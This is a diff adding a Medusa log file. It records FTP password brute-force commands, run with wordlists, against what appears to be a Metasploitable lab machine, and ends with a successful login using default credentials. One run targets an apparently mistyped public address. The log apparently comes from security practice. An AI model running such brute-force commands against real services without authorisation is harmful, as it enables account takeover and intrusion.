@@ -1,0 +1,8 @@
+# Medusa v.2.3 (2026-12-13 13:25:03)
+# medusa -h 198.162.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -O ftp-medusa.log 
+# Medusa has finished (2026-12-13 13:25:24).
+# Medusa v.2.3 (2026-12-13 13:28:13)
+# medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -O ftp-medusa.log 
+# Medusa v.2.3 (2026-12-13 13:29:57)
+# medusa -h 192.168.56.101 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp -O ftp-medusa.log 
+2026-12-13 13:29:57 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
